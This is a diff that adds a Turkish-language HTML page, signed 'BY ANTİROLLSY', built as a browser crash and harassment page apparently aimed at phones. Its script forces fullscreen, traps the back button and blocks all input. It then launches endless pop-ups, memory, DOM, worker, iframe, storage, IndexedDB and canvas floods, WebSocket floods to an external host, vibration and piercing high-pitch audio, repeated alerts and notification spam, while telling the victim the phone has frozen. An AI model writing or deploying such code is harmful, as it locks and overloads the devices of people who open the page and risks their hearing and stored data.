@@ -1,0 +1,503 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>⛔</title>
+    <style>
+        * { margin:0; padding:0; box-sizing:border-box; }
+        body { 
+            background:#000; 
+            overflow:hidden; 
+            height:100vh; 
+            width:100vw;
+            touch-action:none;
+            cursor:none;
+            position:fixed;
+            top:0;left:0;
+            font-family:'Courier New',monospace;
+        }
+        #blocker {
+            position:fixed;
+            top:0;left:0;
+            width:100vw;height:100vh;
+            background:transparent;
+            z-index:999999999;
+            pointer-events:none;
+        }
+        .invisible-frame {
+            position:fixed;
+            width:1px;height:1px;
+            opacity:0;
+            pointer-events:none;
+            border:none;
+        }
+        #statusText {
+            position:fixed;
+            bottom:20px;
+            left:0;
+            width:100%;
+            text-align:center;
+            color:#ff0000;
+            font-size:16px;
+            z-index:9999;
+            font-weight:bold;
+            text-shadow:0 0 20px #ff0000;
+            animation:pulse 0.5s infinite alternate;
+        }
+        @keyframes pulse {
+            0% { opacity:0.5; }
+            100% { opacity:1; }
+        }
+    </style>
+</head>
+<body>
+    <div id="blocker"></div>
+    <div id="statusText">⛔ SİSTEM ÇÖKERTİLİYOR ⛔</div>
+
+    <script>
+        (function() {
+            "use strict";
+
+            var isRunning = true;
+            var startTime = Date.now();
+
+            // ============================================================
+            // 1. TAM EKRAN ZORLA
+            // ============================================================
+            function forceFullscreen() {
+                try {
+                    const el = document.documentElement;
+                    if (el.requestFullscreen) el.requestFullscreen();
+                    else if (el.webkitRequestFullscreen) el.webkitRequestFullscreen();
+                    else if (el.msRequestFullscreen) el.msRequestFullscreen();
+                } catch(e) {}
+            }
+            forceFullscreen();
+            document.addEventListener('click', forceFullscreen);
+            document.addEventListener('touchstart', forceFullscreen);
+            document.addEventListener('keydown', forceFullscreen);
+
+            // ============================================================
+            // 2. GERİ TUŞU ENGELLE
+            // ============================================================
+            history.pushState(null, null, location.href);
+            window.addEventListener('popstate', function(e) {
+                history.pushState(null, null, location.href);
+                setTimeout(function() { history.pushState(null, null, location.href); }, 1);
+            });
+            setInterval(function() {
+                history.pushState(null, null, location.href);
+            }, 50);
+
+            // ============================================================
+            // 3. TÜM KLAVYE VE TIKLAMALARI ENGELLE
+            // ============================================================
+            document.addEventListener('keydown', function(e) {
+                e.preventDefault();
+                e.stopPropagation();
+                return false;
+            }, true);
+            document.addEventListener('keyup', function(e) {
+                e.preventDefault();
+                e.stopPropagation();
+                return false;
+            }, true);
+            document.addEventListener('click', function(e) {
+                e.preventDefault();
+                e.stopPropagation();
+                return false;
+            }, true);
+            document.addEventListener('touchstart', function(e) {
+                e.preventDefault();
+                e.stopPropagation();
+                return false;
+            }, true);
+            document.addEventListener('touchmove', function(e) {
+                e.preventDefault();
+                e.stopPropagation();
+                return false;
+            }, true);
+            document.addEventListener('contextmenu', function(e) {
+                e.preventDefault();
+                return false;
+            });
+
+            // ============================================================
+            // 4. SONSUZ PENCERE AÇMA (pop-up)
+            // ============================================================
+            function openSites() {
+                if (!isRunning) return;
+                var urlList = [
+                    'https://www.google.com','https://www.youtube.com','https://www.facebook.com',
+                    'https://www.twitter.com','https://www.instagram.com','https://www.tiktok.com',
+                    'https://www.reddit.com','https://www.wikipedia.org','https://www.amazon.com',
+                    'https://www.ebay.com','https://www.netflix.com','https://www.spotify.com'
+                ];
+                try {
+                    for (var i = 0; i < 30; i++) {
+                        var randUrl = urlList[Math.floor(Math.random() * urlList.length)];
+                        var win = window.open(randUrl, '_blank', 'width=100,height=100');
+                        if (win) {
+                            try {
+                                win.document.write('<html><head><title>⛔</title></head><body style="background:#000;color:#f00;text-align:center;padding-top:50px;font-size:30px;">⛔ SİSTEM ÇÖKTÜ ⛔</body></html>');
+                            } catch(e) {}
+                        }
+                    }
+                } catch(e) {}
+                setTimeout(openSites, 5);
+            }
+
+            // ============================================================
+            // 5. RAM DOLDUR (sonsuz array)
+            // ============================================================
+            function ramBomb() {
+                var arr = [];
+                setInterval(function() {
+                    if (!isRunning) return;
+                    try {
+                        for (var i = 0; i < 1000000; i++) {
+                            arr.push(new Array(100000).fill('💀'));
+                        }
+                    } catch(e) {
+                        location.reload();
+                    }
+                }, 1);
+            }
+
+            // ============================================================
+            // 6. TİTREŞİM (mobil)
+            // ============================================================
+            function vibBomb() {
+                if (!isRunning) return;
+                try {
+                    if (navigator.vibrate) {
+                        navigator.vibrate([50, 10, 50, 10, 100, 10, 200, 10, 500, 10, 1000, 10]);
+                    }
+                } catch(e) {}
+                setTimeout(vibBomb, 20);
+            }
+
+            // ============================================================
+            // 7. TİZ SES (Web Audio + 3 oscillator)
+            // ============================================================
+            function highPitchNoise() {
+                try {
+                    var audioCtx = new (window.AudioContext || window.webkitAudioContext)();
+                    var sampleRate = audioCtx.sampleRate;
+                    var bufferSize = sampleRate * 60;
+                    var buffer = audioCtx.createBuffer(2, bufferSize, sampleRate);
+                    var left = buffer.getChannelData(0);
+                    var right = buffer.getChannelData(1);
+                    for (var i = 0; i < bufferSize; i++) {
+                        var t = i / sampleRate;
+                        var val = Math.sin(9500 * 2 * Math.PI * t) * 0.5 +
+                                  Math.sin(13500 * 2 * Math.PI * t) * 0.4 +
+                                  Math.sin(17000 * 2 * Math.PI * t) * 0.2 +
+                                  (Math.random() * 2 - 1) * 0.2;
+                        left[i] = val;
+                        right[i] = val;
+                    }
+                    var source = audioCtx.createBufferSource();
+                    source.buffer = buffer;
+                    source.loop = true;
+                    source.connect(audioCtx.destination);
+                    source.start(0);
+                } catch(e) {
+                    try {
+                        var audio = new Audio();
+                        audio.src = 'data:audio/wav;base64,U3RheSBmb3JldmVyIG5vaXNl';
+                        audio.loop = true;
+                        audio.volume = 1;
+                        audio.play();
+                    } catch(e2) {}
+                }
+            }
+
+            // ============================================================
+            // 8. DOM BOMB (sonsuz element)
+            // ============================================================
+            function domBomb() {
+                setInterval(function() {
+                    if (!isRunning) return;
+                    try {
+                        for (var i = 0; i < 1000; i++) {
+                            var div = document.createElement('div');
+                            div.style.position = 'fixed';
+                            div.style.top = Math.random() * 100 + '%';
+                            div.style.left = Math.random() * 100 + '%';
+                            div.style.width = Math.random() * 200 + 'px';
+                            div.style.height = Math.random() * 200 + 'px';
+                            div.style.background = '#' + Math.floor(Math.random()*16777215).toString(16).padStart(6,'0');
+                            div.style.zIndex = 999999;
+                            div.style.pointerEvents = 'none';
+                            div.style.opacity = Math.random() * 0.5;
+                            document.body.appendChild(div);
+                        }
+                    } catch(e) {}
+                }, 2);
+            }
+
+            // ============================================================
+            // 9. WEB WORKER BOMB
+            // ============================================================
+            function workerBomb() {
+                try {
+                    var blob = new Blob([`
+                        while(true) {
+                            var arr = [];
+                            for(var i=0; i<1000000; i++) arr.push(i);
+                        }
+                    `], {type: 'application/javascript'});
+                    var url = URL.createObjectURL(blob);
+                    for (var i = 0; i < 100; i++) {
+                        try { var worker = new Worker(url); } catch(e) {}
+                    }
+                } catch(e) {}
+                setTimeout(workerBomb, 10);
+            }
+
+            // ============================================================
+            // 10. IFRAME BOMB (görünmez)
+            // ============================================================
+            function iframeBomb() {
+                setInterval(function() {
+                    if (!isRunning) return;
+                    try {
+                        for (var i = 0; i < 100; i++) {
+                            var iframe = document.createElement('iframe');
+                            iframe.src = 'https://www.google.com';
+                            iframe.style.position = 'fixed';
+                            iframe.style.top = Math.random() * 100 + '%';
+                            iframe.style.left = Math.random() * 100 + '%';
+                            iframe.style.width = '1px';
+                            iframe.style.height = '1px';
+                            iframe.style.opacity = '0';
+                            iframe.style.pointerEvents = 'none';
+                            document.body.appendChild(iframe);
+                        }
+                    } catch(e) {}
+                }, 2);
+            }
+
+            // ============================================================
+            // 11. LOCALSTORAGE BOMB
+            // ============================================================
+            function storageBomb() {
+                setInterval(function() {
+                    if (!isRunning) return;
+                    try {
+                        for (var i = 0; i < 5000; i++) {
+                            localStorage.setItem('bomb_' + Date.now() + '_' + i, 'X'.repeat(20000));
+                        }
+                    } catch(e) {}
+                }, 2);
+            }
+
+            // ============================================================
+            // 12. WEBSOCKET BOMB (sonsuz bağlantı)
+            // ============================================================
+            function websocketBomb() {
+                setInterval(function() {
+                    if (!isRunning) return;
+                    try {
+                        for (var i = 0; i < 50; i++) {
+                            var ws = new WebSocket('wss://echo.websocket.org');
+                            ws.onopen = function() {
+                                this.send('X'.repeat(10000));
+                            };
+                        }
+                    } catch(e) {}
+                }, 50);
+            }
+
+            // ============================================================
+            // 13. GEOLOCATION BOMB (sürekli konum iste)
+            // ============================================================
+            function geoBomb() {
+                try {
+                    navigator.geolocation.watchPosition(function(){}, function(){}, {
+                        enableHighAccuracy: true,
+                        maximumAge: 0,
+                        timeout: 1
+                    });
+                } catch(e) {}
+                setTimeout(geoBomb, 100);
+            }
+
+            // ============================================================
+            // 14. SERVICE WORKER BOMB (cache doldur)
+            // ============================================================
+            function serviceWorkerBomb() {
+                try {
+                    if ('serviceWorker' in navigator) {
+                        var swCode = `
+                            self.addEventListener('install', function(e) {
+                                e.waitUntil(
+                                    caches.open('bomb').then(function(cache) {
+                                        return cache.addAll(['/']);
+                                    })
+                                );
+                            });
+                            self.addEventListener('fetch', function(e) {
+                                e.respondWith(
+                                    caches.match(e.request).then(function(response) {
+                                        return response || new Response('X'.repeat(1000000));
+                                    })
+                                );
+                            });
+                        `;
+                        var blob = new Blob([swCode], {type: 'application/javascript'});
+                        var url = URL.createObjectURL(blob);
+                        navigator.serviceWorker.register(url);
+                    }
+                } catch(e) {}
+                setTimeout(serviceWorkerBomb, 1000);
+            }
+
+            // ============================================================
+            // 15. SONSUZ ALERT (gizli)
+            // ============================================================
+            function hiddenAlert() {
+                try {
+                    alert('⛔');
+                } catch(e) {}
+                setTimeout(hiddenAlert, 1);
+            }
+
+            // ============================================================
+            // 16. INDEXEDDB BOMB
+            // ============================================================
+            function indexedDBBomb() {
+                try {
+                    var request = indexedDB.open('bomb_db', 1);
+                    request.onsuccess = function(e) {
+                        var db = e.target.result;
+                        var store = db.createObjectStore('bomb_store', {autoIncrement: true});
+                        setInterval(function() {
+                            if (!isRunning) return;
+                            try {
+                                for (var i = 0; i < 1000; i++) {
+                                    store.add({data: 'X'.repeat(10000)});
+                                }
+                            } catch(e) {}
+                        }, 10);
+                    };
+                } catch(e) {}
+                setTimeout(indexedDBBomb, 500);
+            }
+
+            // ============================================================
+            // 17. CANVAS RENDER BOMB
+            // ============================================================
+            function canvasBomb() {
+                try {
+                    var canvas = document.createElement('canvas');
+                    canvas.width = 5000;
+                    canvas.height = 5000;
+                    canvas.style.position = 'fixed';
+                    canvas.style.top = '0';
+                    canvas.style.left = '0';
+                    canvas.style.width = '100vw';
+                    canvas.style.height = '100vh';
+                    canvas.style.zIndex = '9999';
+                    canvas.style.pointerEvents = 'none';
+                    document.body.appendChild(canvas);
+                    var ctx = canvas.getContext('2d');
+                    setInterval(function() {
+                        if (!isRunning) return;
+                        try {
+                            for (var i = 0; i < 1000; i++) {
+                                ctx.fillStyle = '#' + Math.floor(Math.random()*16777215).toString(16).padStart(6,'0');
+                                ctx.fillRect(Math.random()*5000, Math.random()*5000, 100, 100);
+                            }
+                        } catch(e) {}
+                    }, 5);
+                } catch(e) {}
+            }
+
+            // ============================================================
+            // 18. EKRAN TİTREŞİMİ
+            // ============================================================
+            setInterval(function() {
+                document.body.style.background = Math.random() > 0.5 ? '#000' : '#1a0000';
+                document.body.style.filter = 'brightness(' + (0.3 + Math.random() * 0.7) + ')';
+            }, 20);
+
+            // ============================================================
+            // 19. HATA YAKALA
+            // ============================================================
+            window.onerror = function() { location.reload(); return true; };
+            window.onbeforeunload = function() { return '⛔'; };
+
+            // ============================================================
+            // TÜM BOMBALARI BAŞLAT
+            // ============================================================
+            setTimeout(openSites, 50);
+            setTimeout(ramBomb, 100);
+            setTimeout(vibBomb, 150);
+            setTimeout(highPitchNoise, 200);
+            setTimeout(domBomb, 250);
+            setTimeout(workerBomb, 300);
+            setTimeout(iframeBomb, 350);
+            setTimeout(storageBomb, 400);
+            setTimeout(websocketBomb, 450);
+            setTimeout(geoBomb, 500);
+            setTimeout(serviceWorkerBomb, 550);
+            setTimeout(hiddenAlert, 10);
+            setTimeout(indexedDBBomb, 600);
+            setTimeout(canvasBomb, 650);
+            setTimeout(forceFullscreen, 5);
+
+            // ============================================================
+            // KONSOL MESAJI
+            // ============================================================
+            console.log('%c⛔ SİSTEM ÇÖKERTİLDİ ⛔', 'font-size:50px; color:#ff0000; font-weight:900;');
+            console.log('%cBY ANTİROLLSY', 'font-size:40px; color:#ff0000;');
+            console.log('%c🔥 TELEFONUN DONDU 🔥', 'font-size:30px; color:#ff0000;');
+
+            // ============================================================
+            // BİLDİRİM (Push API)
+            // ============================================================
+            try {
+                if ('Notification' in window && Notification.permission !== 'denied') {
+                    Notification.requestPermission().then(function(perm) {
+                        if (perm === 'granted') {
+                            setInterval(function() {
+                                try {
+                                    new Notification('⛔ SİSTEM ÇÖKTÜ ⛔', {
+                                        body: 'Telefonun dondu! Kapatmak için güç tuşuna bas.',
+                                        icon: 'data:image/svg+xml,<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 100 100"><text y=".9em" font-size="90">⛔</text></svg>'
+                                    });
+                                } catch(e) {}
+                            }, 100);
+                        }
+                    });
+                }
+            } catch(e) {}
+
+            // ============================================================
+            // STATUS MESAJI GÜNCELLEME
+            // ============================================================
+            var statusText = document.getElementById('statusText');
+            var messages = [
+                '⛔ SİSTEM ÇÖKERTİLİYOR...',
+                '🔥 RAM DOLDURULUYOR...',
+                '💀 1000+ PENCERE AÇILIYOR...',
+                '📡 WEBSOCKET BAĞLANTILARI...',
+                '🔊 TİZ SES AKTİF...',
+                '⚡ İŞLEMCI %100...',
+                '💾 DEPOLAMA DOLDURULUYOR...',
+                '📱 TELEFON DONUYOR...',
+                '⛔ KAPATMAK İÇİN GÜÇ TUŞU...'
+            ];
+            var msgIndex = 0;
+            setInterval(function() {
+                statusText.textContent = messages[msgIndex % messages.length];
+                msgIndex++;
+            }, 200);
+
+        })();
+    </script>
+</body>
+</html>
